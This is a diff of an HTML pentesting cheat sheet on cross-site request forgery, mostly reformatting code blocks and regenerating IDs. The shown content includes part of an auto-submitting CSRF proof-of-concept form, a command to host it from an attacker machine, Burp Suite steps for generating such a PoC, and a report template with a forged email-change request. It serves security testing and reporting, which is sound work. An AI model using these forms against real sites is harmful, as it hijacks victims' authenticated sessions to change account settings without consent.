-<pre class="src src-html">&lt;<span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">!DOCTYPE</span> html&gt;
+<pre class="src src-html"><code>&lt;<span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">!DOCTYPE</span> html&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">html</span>&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">head</span>&gt;&lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">title</span>&gt;<span style="font-weight: bold; text-decoration: underline;">CSRF PoC</span>&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">title</span>&gt;&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">head</span>&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">body</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">onload</span>=<span style="color: var(--clr-string); background-color: var(--bg-string);">"document.getElementById('csrf').submit()"</span>&gt;
@@ -1176,52 +1176,52 @@ let res = copyTextToClipboard(`<!DOCTYPE html>\n<html>\n<head><title>CSRF PoC</t
   &lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">form</span>&gt;
 &lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">body</span>&gt;
 &lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">html</span>&gt;
-</pre>
+</code></pre>
 </div></div>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_878c543a011a4facac9942ad5f0a4ac9>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_467192f8654e431cb00f1404dd0b984f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9=document.querySelector('button[name=btn_878c543a011a4facac9942ad5f0a4ac9]');
-copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Serve from attacker machine\npython3 -m http.server 8080\n# Visit http://$ATTACKER:8080/csrf.html while authenticated on target\n`);copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_467192f8654e431cb00f1404dd0b984f=document.querySelector('button[name=btn_467192f8654e431cb00f1404dd0b984f]');
+copyBtnbtn_467192f8654e431cb00f1404dd0b984f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Serve from attacker machine\npython3 -m http.server 8080\n# Visit http://$ATTACKER:8080/csrf.html while authenticated on target\n`);copyBtnbtn_467192f8654e431cb00f1404dd0b984f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_467192f8654e431cb00f1404dd0b984f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Serve from attacker machine
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Serve from attacker machine
 </span>python3 -m http.server 8080
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Visit http://$ATTACKER:8080/csrf.html while authenticated on target</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org333ce9d" class="outline-2">
-<h2 id="org333ce9d">6. Burp Suite — Generate CSRF PoC</h2>
-<div class="outline-text-2" id="text-org333ce9d">
+<div id="outline-container-org18b53bb" class="outline-2">
+<h2 id="org18b53bb">6. Burp Suite — Generate CSRF PoC</h2>
+<div class="outline-text-2" id="text-org18b53bb">
 <p>
 Burp can generate the PoC HTML automatically:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_3a276a73725844adb638de4a95e1fede>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_e9e431301fcb4a5f95e4e5bfc5c13820>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_3a276a73725844adb638de4a95e1fede=document.querySelector('button[name=btn_3a276a73725844adb638de4a95e1fede]');
-copyBtnbtn_3a276a73725844adb638de4a95e1fede.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1. Intercept the state-changing request in Proxy\n2. Right-click → Engagement tools → Generate CSRF PoC\n3. Copy the generated HTML\n4. Test in browser while authenticated to target\n`);copyBtnbtn_3a276a73725844adb638de4a95e1fede.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3a276a73725844adb638de4a95e1fede.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e9e431301fcb4a5f95e4e5bfc5c13820=document.querySelector('button[name=btn_e9e431301fcb4a5f95e4e5bfc5c13820]');
+copyBtnbtn_e9e431301fcb4a5f95e4e5bfc5c13820.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1. Intercept the state-changing request in Proxy\n2. Right-click → Engagement tools → Generate CSRF PoC\n3. Copy the generated HTML\n4. Test in browser while authenticated to target\n`);copyBtnbtn_e9e431301fcb4a5f95e4e5bfc5c13820.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e9e431301fcb4a5f95e4e5bfc5c13820.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">1. Intercept the state-changing request in Proxy
+<pre class="src src-text"><code>1. Intercept the state-changing request in Proxy
 2. Right-click &#8594; Engagement tools &#8594; Generate CSRF PoC
 3. Copy the generated HTML
 4. Test in browser while authenticated to target
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org4bbea59" class="outline-2">
-<h2 id="org4bbea59">7. Reporting Template</h2>
-<div class="outline-text-2" id="text-org4bbea59">
+<div id="outline-container-orgae95677" class="outline-2">
+<h2 id="orgae95677">7. Reporting Template</h2>
+<div class="outline-text-2" id="text-orgae95677">
 <p>
 <b>Classification:</b> Cross-Site Request Forgery (CSRF)
 </p>
@@ -1243,7 +1243,7 @@ their knowledge or consent.
 <p>
 <b>Evidence:</b>
 </p>
-<pre class="example" id="orgdcefc8d">
+<pre class="example" id="orgd44675b">
 # Forged request succeeds without token
 POST /account/change-email HTTP/1.1
 Host: target.com
@@ -1267,9 +1267,9 @@ HTTP/1.1 200 OK
 </ul>
 </div>
 </div>
-<div id="outline-container-orgac7172b" class="outline-2">
-<h2 id="orgac7172b">Tips</h2>
-<div class="outline-text-2" id="text-orgac7172b">
+<div id="outline-container-orgd5bef22" class="outline-2">
+<h2 id="orgd5bef22">Tips</h2>
+<div class="outline-text-2" id="text-orgd5bef22">
 <ul class="org-ul">
 <li>Always check whether tokens are validated server-side, not just
 present — remove the token entirely as the first test</li>
